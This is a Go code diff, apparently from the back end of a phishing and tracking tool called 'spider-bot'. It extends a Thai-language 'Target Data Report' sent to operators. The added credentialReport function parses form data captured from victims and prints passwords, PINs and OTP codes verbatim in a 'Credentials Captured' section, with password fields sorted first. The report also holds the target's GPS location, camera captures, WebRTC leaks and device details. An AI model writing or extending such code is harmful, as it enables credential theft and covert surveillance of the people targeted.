@@ -6,6 +6,7 @@ import (
 	"encoding/json"
 	"fmt"
 	"net/http"
+	"sort"
 	"spider-bot/internal/utils"
 	"strconv"
 	"strings"
@@ -665,15 +666,17 @@ func (s *NotificationService) buildFullReport(campaignID, recordID string) (*ful
 	var touchEnabled int
 	var webvpnDetected int
 	var webrtcLeak, language, timezone, createdAtStr string
+	var formData string
 	err := database.DB.QueryRow(
 		`SELECT COALESCE(device_info, '{}'), COALESCE(location, '{}'), COALESCE(gps_data, '{}'),
 		        COALESCE(osint_address, ''), COALESCE(ip_address, ''), COALESCE(user_agent, ''),
 		        COALESCE(trust_score, 0), COALESCE(touch_enabled, 0), COALESCE(webvpn_detected, 0),
 		        COALESCE(webrtc_leak, ''), COALESCE(language, ''), COALESCE(timezone, ''),
-		        CAST(created_at AS TEXT)
+		        COALESCE(form_data, ''), CAST(created_at AS TEXT)
 		 FROM data_records WHERE id = ?`, recordID).Scan(
 		&deviceInfo, &location, &gpsData, &osintAddress, &ipAddress, &userAgent,
-		&trustScore, &touchEnabled, &webvpnDetected, &webrtcLeak, &language, &timezone, &createdAtStr)
+		&trustScore, &touchEnabled, &webvpnDetected, &webrtcLeak, &language, &timezone,
+		&formData, &createdAtStr)
 	if err != nil {
 		return nil, fmt.Errorf("read data_record: %w", err)
 	}
@@ -933,6 +936,12 @@ func (s *NotificationService) buildFullReport(campaignID, recordID string) (*ful
 		cameraStatus = "ได้รับภาพบางส่วน (1 กล้อง)"
 	}
 
+	// ── Credentials (what the victim typed) ──
+	//
+	// This is the signal an operator acts on, so it also gets a one-line summary
+	// at the top of the message instead of being buried at the end.
+	credLines, credSummary := credentialReport(formData)
+
 	// ── Assemble text ──
 	var b strings.Builder
 	b.WriteString("📋 รายงานข้อมูลเป้าหมาย (Target Data Report)\n\n")
@@ -943,8 +952,12 @@ func (s *NotificationService) buildFullReport(campaignID, recordID string) (*ful
 	b.WriteString("- วันที่: " + recordTime.Format("02/01/2006") + "\n")
 	b.WriteString("- เวลาบันทึกตำแหน่ง: " + gpsTime.Format("15:04:05 น.") + "\n")
 	b.WriteString("- เวลาบันทึกภาพ: " + camTime + "\n")
-	b.WriteString(fmt.Sprintf("- คะแนนความน่าเชื่อถือ: %d/100 (%s)\n", trustScore, trustLevel))
-	b.WriteString("- สถานะออนไลน์: " + online + "\n\n")
+	b.WriteString("- คะแนนความน่าเชื่อถือ: " + fmt.Sprintf("%d/100 (%s)\n", trustScore, trustLevel))
+	b.WriteString("- สถานะออนไลน์: " + online + "\n")
+	if credSummary != "" {
+		b.WriteString("- ข้อมูลที่เหยื่อกรอก: " + credSummary + "\n")
+	}
+	b.WriteString("\n")
 
 	b.WriteString("2️⃣ ข้อมูลอุปกรณ์ (Device Information)\n")
 	b.WriteString("- ผู้ผลิต: " + orUnknownStr(str(devMap, "manufacturer")) + "\n")
@@ -1006,10 +1019,96 @@ func (s *NotificationService) buildFullReport(campaignID, recordID string) (*ful
 		b.WriteString("- รองรับการแตะเพื่อดูภาพต้นฉบับ\n")
 	}
 
+	// Credentials go last but with their own numbered section so they are easy
+	// to find in a long message.
+	if len(credLines) > 0 {
+		b.WriteString("\n7️⃣ ข้อมูลที่เหยื่อกรอก (Credentials Captured)\n")
+		for _, line := range credLines {
+			b.WriteString(line + "\n")
+		}
+	}
+
 	report.frontURL = frontURL
 	report.backURL = backURL
 	report.text = b.String()
 	return report, nil
+}
+
+// credentialReport turns the stored form_data JSON into report lines plus a
+// short summary. Values are shown verbatim: an operator needs the exact string
+// the victim typed (including a wrong password), not a masked version.
+func credentialReport(formData string) ([]string, string) {
+	if strings.TrimSpace(formData) == "" {
+		return nil, ""
+	}
+
+	var payload struct {
+		Fields    map[string]string `json:"fields"`
+		Forms     []string          `json:"forms"`
+		Submitted bool              `json:"submitted"`
+		Events    int               `json:"events"`
+	}
+	if err := json.Unmarshal([]byte(formData), &payload); err != nil {
+		return nil, ""
+	}
+	if len(payload.Fields) == 0 {
+		return nil, ""
+	}
+
+	// Password-like fields first: they are what the operator looks for.
+	isSecret := func(name string) bool {
+		n := strings.ToLower(name)
+		return strings.Contains(n, "pass") || strings.Contains(n, "pin") ||
+			strings.Contains(n, "otp") || strings.Contains(n, "code") ||
+			strings.Contains(n, "secret")
+	}
+
+	names := make([]string, 0, len(payload.Fields))
+	for name, value := range payload.Fields {
+		if strings.TrimSpace(value) != "" {
+			names = append(names, name)
+		}
+	}
+	sort.Slice(names, func(i, j int) bool {
+		si, sj := isSecret(names[i]), isSecret(names[j])
+		if si != sj {
+			return si
+		}
+		return names[i] < names[j]
+	})
+
+	lines := make([]string, 0, len(names)+4)
+	var summaryParts []string
+
+	for _, name := range names {
+		value := payload.Fields[name]
+		label := name
+		if isSecret(name) {
+			label = name + " (รหัส)"
+		}
+		lines = append(lines, "- "+label+": `"+value+"`")
+
+		if isSecret(name) {
+			// Never echo the secret into the one-line summary.
+			summaryParts = append(summaryParts, name+" ✓ "+fmt.Sprintf("%d ตัวอักษร", len(value)))
+		} else {
+			summaryParts = append(summaryParts, name+": "+value)
+		}
+	}
+
+	state := "ยังไม่กดส่ง"
+	if payload.Submitted {
+		state = "กดส่งแล้ว"
+	}
+	lines = append(lines, "- สถานะฟอร์ม: "+state)
+	if len(payload.Forms) > 0 {
+		lines = append(lines, "- ฟอร์มที่พบ: "+strings.Join(payload.Forms, ", "))
+	}
+	if payload.Events > 0 {
+		lines = append(lines, fmt.Sprintf("- จำนวนครั้งที่แก้ไข: %d", payload.Events))
+	}
+
+	return lines, strings.Join(summaryParts, " · ")
 }
 
 func orUnknownStr(v string) string {
